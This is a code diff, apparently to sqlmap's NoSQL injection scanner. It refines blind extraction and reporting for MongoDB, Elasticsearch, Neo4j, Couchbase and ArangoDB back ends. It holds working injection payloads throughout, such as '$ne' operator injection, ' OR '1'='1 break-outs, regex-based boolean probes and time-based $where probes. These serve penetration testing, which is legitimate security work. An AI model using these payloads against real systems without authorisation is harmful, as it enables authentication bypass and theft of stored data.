+        if low >= NOSQL_MAX_LENGTH:                             # Note: (probably) longer value, hence the rest of it has to be matched too
+            logger.warning("value is at least %d characters long, so the retrieved one might be truncated" % NOSQL_MAX_LENGTH)
+            tail = tail.replace("{%d}", "{%d,}")
+
         retVal = ""
         for _ in xrange(low):
+            # Note: without the length being respected, characters of a shorter value (i.e. from other document) could be mixed in
+            rest = tail % (low - _ - 1)
             lo, hi = NOSQL_CHAR_MIN, NOSQL_CHAR_MAX
-            if not truth(charValue(retVal, _klass(lo, hi))):
-                retVal += '?'                                   # character outside the printable-ASCII range
+            if not truth(charValue(retVal, _klass(lo, hi) + rest)):
+                retVal += UNKNOWN_CHAR                          # character outside the printable-ASCII range
                 continue
             while lo < hi:
                 mid = (lo + hi) // 2
-                if truth(charValue(retVal, _klass(lo, mid))):
+                if truth(charValue(retVal, _klass(lo, mid) + rest)):
                     hi = mid
                 else:
                     lo = mid + 1
@@ -987,12 +1076,12 @@ def _extract(template, fetchFn, lengthValue, charValue, truthFn=None, strict=Fal
     except InconclusiveError:
         # a structural caller must SEE the abort (to mark the dump partial / abort), not read it as
         # end-of-data; a per-value caller instead gets None and renders an inconclusive marker
-        logger.warning("NoSQL extraction aborted for a value (oracle inconclusive after retries)")
+        logger.warning("NoSQL extraction aborted for a value (responses still inconclusive after retries)")
         if strict:
             raise
         return None
 
-    return retVal
+    return retVal.replace(UNKNOWN_CHAR, '?')
 
 def _resolve(place, parameter, key):
     """Tries each NoSQL dialect in turn; the first that detects fixes the back-end and the extraction
@@ -1002,25 +1091,25 @@ def _resolve(place, parameter, key):
     field = "u.%s" % key
 
     template = _detectMongo(place, parameter)
-    if template:
+    if template is not None:
         falseModel = _reproduced(lambda: _fetch(place, parameter, "$in", NOSQL_SENTINEL, isArray=True))   # matches nothing
         return Vector(_fingerprintMongo(place, parameter),
                       lambda value: _fetch(place, parameter, "$regex", value),
                       lambda n: "(?s)^.{%d,}$" % n,   # (?s): a value containing '\n' must still match its own length (else the $-anchored probe fails for every n -> empty result)
-                      lambda known, klass: "^%s%s" % (re.escape(known), klass),
+                      lambda known, klass: "^%s%s" % (_javaEscape(known), klass),
                       template=template, bypass='{"$ne": null}', falseModel=falseModel)
 
     template = _detectES(place, parameter)
-    if template:
+    if template is not None:
         falseModel = _reproduced(lambda: _fetchValue(place, parameter, NOSQL_SENTINEL))                   # literal sentinel matches nothing
         return Vector(_fingerprintLucene(place, parameter),
                       lambda value: _fetchValue(place, parameter, value),
                       lambda n: "/.{%d,}/" % n,
-                      lambda known, klass: "/%s%s.*/" % (_lucene(known), klass),
-                      template=template, bypass='*', falseModel=falseModel)
+                      lambda known, klass: "/%s%s/" % (_lucene(known), klass),
+                      template=template, bypass='*', falseModel=falseModel, tail=".{%d}")       # Note: implicitly anchored, without support for '$'
 
     template = _detectCypher(place, parameter)
-    if template:
+    if template is not None:
         constraint = _constraint(place, parameter)
 
         # Neo4j Cypher, Couchbase N1QL and DynamoDB PartiQL all share the ' OR '1'='1 break-out - which
@@ -1044,10 +1133,11 @@ def _resolve(place, parameter, key):
                 # `bound=True` label would be false (the reviewer's P0-6). When `constraint` is empty the
                 # clause is just the predicate and bound=False, honestly marking the dump representative.
                 # never-matching regexp body = the FALSE model (bound identically to the extraction)
+                constraint = _binding(place, parameter, lambda _: _confirm(place, parameter, "%s' OR (%s'1'='1') OR '1'='2" % (NOSQL_SENTINEL, _), "%s' OR (%s'1'='2') OR '1'='2" % (NOSQL_SENTINEL, _)))
                 cbFalse = _reproduced(lambda: _fetchValue(place, parameter, "%s' OR (%sREGEXP_CONTAINS(%s, '^%s')) OR '1'='2" % (NOSQL_SENTINEL, constraint, field, NOSQL_SENTINEL)))
                 return Vector("Couchbase",
                               lambda value: _fetchValue(place, parameter, value),
-                              lambda n: "%s' OR (%sREGEXP_CONTAINS(%s, '^.{%d,}')) OR '1'='2" % (NOSQL_SENTINEL, constraint, field, n),
+                              lambda n: "%s' OR (%sREGEXP_CONTAINS(%s, '(?s)^.{%d,}')) OR '1'='2" % (NOSQL_SENTINEL, constraint, field, n),
                               lambda known, klass: "%s' OR (%sREGEXP_CONTAINS(%s, '^%s')) OR '1'='2" % (NOSQL_SENTINEL, constraint, field, _quoted(_javaEscape(known) + klass)),
                               template=template, bypass="' OR '1'='1",
                               dump=lambda: _enumDump(place, parameter,
@@ -1063,13 +1153,11 @@ def _resolve(place, parameter, key):
 
         return Vector("Neo4j", None, None, None, template=template, bypass="' OR '1'='1",
                       dump=lambda: _cypherDump(place, parameter) or _enumDump(place, parameter,
-                                             lambda expr, rb: "%s' OR %s%s =~ '^%s.*" % (NOSQL_SENTINEL, constraint, expr, rb),
+                                             lambda expr, rb: "%s' OR %s%s =~ '(?s)^%s.*" % (NOSQL_SENTINEL, constraint, expr, rb),
                                              lambda i: "keys(u)[%d]" % i, lambda n: "toString(u[%s])" % _propLiteral(n)))
 
     template = _detectAQL(place, parameter)
-    if template:
-        constraint = _constraint(place, parameter, "==", " && ")
-
+    if template is not None:
         # ArangoDB AQL and MongoDB $where (server-side JavaScript) both satisfy the ' || '1'=='1
         # break-out; tell them apart by which regexp-match primitive holds - AQL '=~' or a JS /re/.test().
         # Attribute a back-end ONLY on a positive primitive; if NEITHER confirms, don't default to
@@ -1077,9 +1165,11 @@ def _resolve(place, parameter, key):
         aqlRegex = _confirm(place, parameter, "%s' || ('x' =~ '.') || '1'=='2" % NOSQL_SENTINEL, "%s' || ('x' =~ 'y') || '1'=='2" % NOSQL_SENTINEL)
         if not aqlRegex:
             if _confirm(place, parameter, "%s' || /./.test('x') || '1'=='2" % NOSQL_SENTINEL, "%s' || /y/.test('x') || '1'=='2" % NOSQL_SENTINEL):
-                bound = _constraint(place, parameter, "==", "&&", prefix="this.")
+                bound = _binding(place, parameter, lambda _: _confirm(place, parameter, "%s' || (%strue) || '1'=='2" % (NOSQL_SENTINEL, _), "%s' || (%sfalse) || '1'=='2" % (NOSQL_SENTINEL, _)), "==", "&&", prefix="this.")
                 whereTemplate = _fetchValue(place, parameter, "%s' || (%sthis.%s) || '1'=='2" % (NOSQL_SENTINEL, bound, key))
                 whereFalse = _reproduced(lambda: _fetchValue(place, parameter, "%s' || (%sthis.%s&&/%s/.test(this.%s)) || '1'=='2" % (NOSQL_SENTINEL, bound, key, NOSQL_SENTINEL, key)))
+                if whereFalse is not None and _ratio(whereTemplate, whereFalse) >= UPPER_RATIO_BOUND:
+                    whereFalse = None       # Note: no such field (i.e. its name differs from the name of parameter), hence there is nothing to extract
                 return Vector("MongoDB ($where)",
                               lambda value: _fetchValue(place, parameter, value),
                               lambda n: "%s' || (%sthis.%s&&this.%s.length>=%d) || '1'=='2" % (NOSQL_SENTINEL, bound, key, key, n),
@@ -1087,10 +1177,11 @@ def _resolve(place, parameter, key):
                               template=whereTemplate, bypass="' || '1'=='1", falseModel=whereFalse)
             return None
 
+        constraint = _binding(place, parameter, lambda _: _confirm(place, parameter, "%s' || (%strue) || '1'=='2" % (NOSQL_SENTINEL, _), "%s' || (%sfalse) || '1'=='2" % (NOSQL_SENTINEL, _)), "==", " && ")
         aqlFalse = _reproduced(lambda: _fetchValue(place, parameter, "%s' || (%s%s =~ '^%s') || '1'=='2" % (NOSQL_SENTINEL, constraint, field, NOSQL_SENTINEL)))
         return Vector("ArangoDB",
                       lambda value: _fetchValue(place, parameter, value),
-                      lambda n: "%s' || (%s%s =~ '^.{%d,}') || '1'=='2" % (NOSQL_SENTINEL, constraint, field, n),
+                      lambda n: "%s' || (%s%s =~ '(?s)^.{%d,}') || '1'=='2" % (NOSQL_SENTINEL, constraint, field, n),
                       lambda known, klass: "%s' || (%s%s =~ '^%s') || '1'=='2" % (NOSQL_SENTINEL, constraint, field, _quoted(_javaEscape(known) + klass)),
                       template=template, bypass="' || '1'=='1",
                       dump=lambda: _enumDump(place, parameter,
@@ -1105,13 +1196,19 @@ def _resolve(place, parameter, key):
         if dbms == "Neo4j":                                     # bind the dump to the injected numeric field (e.g. u.id = 1)
             value = (_originalValue(place, parameter) or "1").strip()
             dump = lambda: _enumDump(place, parameter,
-                                     lambda expr, rb: "%s AND (%s =~ '^%s.*')" % (value, expr, rb),
+                                     lambda expr, rb: "%s AND (%s =~ '(?s)^%s.*')" % (value, expr, rb),
                                      lambda i: "keys(u)[%d]" % i, lambda n: "toString(u[%s])" % _propLiteral(n))
         return Vector(dbms, None, None, None, template=template, bypass=bypass, dump=dump)
 
     threshold = _detectWhere(place, parameter)
     if threshold is not None:
-        bound = _constraint(place, parameter, "==", "&&", prefix="d.")
+        def holds(constraint):
+            try:
+                return _timedBit(place, parameter, _whereDelay("%strue" % constraint), threshold)
+            except InconclusiveError:
+                return False
+
+        bound = _binding(place, parameter, holds, "==", "&&", prefix="d.")
         # with no sibling constraint the $where busy-loop matches whichever document(s) the scan
         # reaches, so Object.keys(d)/String(d[k]) are not proven to come from ONE record -> representative
         return Vector("MongoDB ($where)", None, None, None,
@@ -1155,7 +1252,7 @@ def _records(page):
             for row in rows:
                 columns.extend(_ for _ in row if _ not in columns)
             return columns, [[("NULL" if row[_] is None else _clean("%s" % row[_])) if _ in row else "" for _ in columns] for row in rows]
-    except (ValueError, TypeError):
+    except (ValueError, TypeError, RecursionError):
         pass
 
     for body in re.findall(r"(?is)<table[^>]*>(.*?)</table>", page or ""):
@@ -1173,24 +1270,16 @@ def _records(page):
 
     return None
 
-def _grid(columns, rows):
-    """Renders (columns, rows) as a sqlmap-style ASCII table"""
-
-    widths = [max([len(columns[index])] + [len(row[index]) for row in rows if index < len(row)]) for index in xrange(len(columns))]
-    separator = '+' + '+'.join('-' * (width + 2) for width in widths) + '+'
-    line = lambda cells: "| " + " | ".join((cells[index] if index < len(cells) else "").ljust(widths[index]) for index in xrange(len(columns))) + " |"
-    return "\n".join([separator, line(columns), separator] + [line(row) for row in rows] + [separator])
-
 def _dumpInband(place, key, page):
     """Renders in-band records as a regular sqlmap-style table, or falls back to cleaned text"""
 
     parsed = _records(page)
     if parsed:
         columns, rows = parsed
-        conf.dumper.singleString("NoSQL: %s parameter '%s' in-band records [%d]:\n%s" % (place, key, len(rows), _grid(columns, rows)))
+        reportRecords("NoSQL: %s parameter '%s' in-band records [%d]" % (place, key, len(rows)), "Records", columns, rows)
     else:
         text = re.sub(r"\s+", " ", re.sub(r"(?s)<[^>]+>", " ", page)).strip()
-        conf.dumper.singleString("NoSQL: %s parameter '%s' in-band data: %s" % (place, key, text[:NOSQL_DUMP_LIMIT]))
+        reportText("NoSQL: %s parameter '%s' in-band data: " % (place, key), "Response", text[:NOSQL_DUMP_LIMIT])
 
 def nosqlScan():
     """Entry point for '--nosql': detects NoSQL injection (MongoDB/CouchDB operator, Lucene
@@ -1219,7 +1308,7 @@ def nosqlScan():
         for parameter in list(conf.paramDict[place].keys()):
             key = _jsonKey(parameter)
 
-            if conf.testParameter and not any(_ in conf.testParameter for _ in (key, parameter)):
+            if skipParameter(place, parameter):
                 continue
 
             tested += 1
@@ -1238,26 +1327,26 @@ def nosqlScan():
 
             # standard sqlmap-style injection-point summary (reproducible vector)
             if vector.bypass == '{"$ne": null}':
-                title, payload = "operator injection", "%s[$ne]=%s" % (key, NOSQL_SENTINEL)
+                title, name, value = "operator injection", "%s[$ne]" % key, NOSQL_SENTINEL
             elif vector.bypass == '*':
-                title, payload = "Lucene query_string injection", "%s=*" % key
+                title, name, value = "Lucene query_string injection", key, "*"
             elif vector.bypass:
                 context = "numeric" if vector.bypass[:1].isdigit() else "string"
-                title, payload = "boolean-based blind (%s)" % context, "%s=%s" % (key, vector.bypass)
+                title, name, value = "boolean-based blind (%s)" % context, key, vector.bypass
             elif vector.dump is not None:
-                title, payload = "time-based blind (server-side JavaScript $where)", "%s=' || (sleep loop) || '" % key
+                title, name, value = "time-based blind (server-side JavaScript $where)", key, "' || (sleep loop) || '"
             else:
-                title, payload = "error-based", "%s=%s'" % (key, _originalValue(place, parameter) or "1")
-            report = "---\nParameter: %s (%s)\n    Type: NoSQL injection\n    Title: %s %s\n    Payload: %s\n---" % (key, place, vector.dbms, title, payload)
-            conf.dumper.singleString(report)
+                title, name, value = "error-based", key, "%s'" % (_originalValue(place, parameter) or "1")
+            payload = "%s=%s" % (name, value)
+            reportFinding(key, place, "NoSQL injection", "%s %s" % (vector.dbms, title), value, vector.dbms, name=name)
 
             if vector.bypass:
                 # report the payload ACTUALLY tested (e.g. '[$ne]=<sentinel>'), not an idealized form
                 # like '{"$ne": null}' that was never sent - `null` can behave differently server-side
-                infoMsg = "%s parameter '%s' can be coerced always-true with '%s' (e.g. authentication/filter bypass)" % (place, key, payload)
+                infoMsg = "%s parameter '%s' can be forced to always evaluate as true with '%s' (e.g. for authentication/filter bypass)" % (place, key, payload)
                 logger.info(infoMsg)
 
-            dumped = False
+            dumped, single = False, False
 
             # a named whole-document dump is preferred over the unnamed in-band table
             if vector.dump is not None:
@@ -1275,16 +1364,16 @@ def nosqlScan():
                     status = []
                     if not bound:
                         status.append("REPRESENTATIVE: record identity unproven")
-                        logger.warning("no unique-record binding (no native record id / cardinality-one proof); fields below are REPRESENTATIVE and may not all belong to the same document")
+                        logger.warning("unable to identify individual documents, so the fields below might belong to different documents")
                     if not complete:
-                        status.append("PARTIAL: oracle inconclusive / cap reached")
-                        logger.warning("the document dump is INCOMPLETE")
+                        status.append("PARTIAL: inconclusive responses or record limit reached")
+                        logger.warning("the document dump is incomplete")
                     header = "documents" if len(rows) != 1 else "document"
                     tag = (" [%s]" % "; ".join(status)) if status else " [COMPLETE]"
-                    conf.dumper.singleString("NoSQL: %s parameter '%s' %s%s:\n%s" % (place, key, header, tag, _grid(columns, rows)))
-                    dumped = True
+                    reportRecords("NoSQL: %s parameter '%s' %s%s" % (place, key, header, tag), "Documents", columns, rows, "; ".join(status) or None)
+                    dumped, single = True, len(rows) == 1
 
-            if not dumped and vector.template is not None:
+            if (not dumped or single) and vector.template is not None:
                 exposure = _inband(place, parameter, vector.template)
                 if exposure:
                     infoMsg = "the always-true payload returns additional records (in-band data exposure)"
@@ -1292,25 +1381,25 @@ def nosqlScan():
                     _dumpInband(place, key, exposure)
                     dumped = True
 
-            if vector.lengthValue is not None:
+            if vector.lengthValue is not None and not single:       # Note: already in the dumped document
                 # content extraction needs BOTH models: without a calibrated false model, classification
                 # would be one-sided (an unrelated usable page -> a fabricated false bit), so DISABLE
                 # extraction rather than risk corrupt data (the reviewer's invariant)
                 if vector.truth is None and vector.falseModel is None:
-                    logger.warning("%s parameter '%s': content extraction disabled - could not calibrate a false model "
-                                   "(one-sided classification risks fabricated values)" % (place, key))
+                    logger.warning("%s parameter '%s': content extraction disabled (unable to reliably "
+                                   "tell true from false responses)" % (place, key))
                 else:
                     value = _extract(vector.template, vector.fetch, vector.lengthValue, vector.charValue,
-                                     vector.truth, falseModel=vector.falseModel)
+                                     vector.truth, falseModel=vector.falseModel, tail=vector.tail)
                     if value is not None:
-                        conf.dumper.singleString("NoSQL: %s parameter '%s' -> %s" % (place, key, repr(value)))
+                        reportText("NoSQL: %s parameter '%s' -> " % (place, key), "Value of '%s'" % key, value, shown=repr(value))
                         dumped = True
 
             if not dumped:
                 if vector.template is None and vector.truth is None and vector.dump is None:
-                    warnMsg = "injection is detection-only for back-end '%s' (no extraction oracle for this engine)" % vector.dbms
+                    warnMsg = "data extraction is not supported for back-end '%s' (detection only)" % vector.dbms
                 else:
-                    warnMsg = "injection on '%s' is confirmed but yielded no data here: this point exposes only a boolean oracle on a non-extractable (e.g. numeric) field. Target a string-compared parameter (e.g. a login/search field) to blindly read a value" % key
+                    warnMsg = "injection on parameter '%s' is confirmed, but no data can be retrieved through it (non-string field). Try a string parameter instead (e.g. login or search field)" % key
                 logger.warning(warnMsg)
 
     if not found:
@@ -1318,7 +1407,7 @@ def nosqlScan():
         logger.warning(warnMsg)
         if _sqlErrorSeen:
             warnMsg = "a NoSQL probe triggered a back-end DBMS (SQL) error, which strongly suggests the "
-            warnMsg += "target is a classic SQL injection - re-run without '--nosql' to test for it"
+            warnMsg += "target is vulnerable to classic SQL injection. Rerun without switch '--nosql' to test for it"
             logger.warning(warnMsg)
 
     logger.info("NoSQL scan complete")
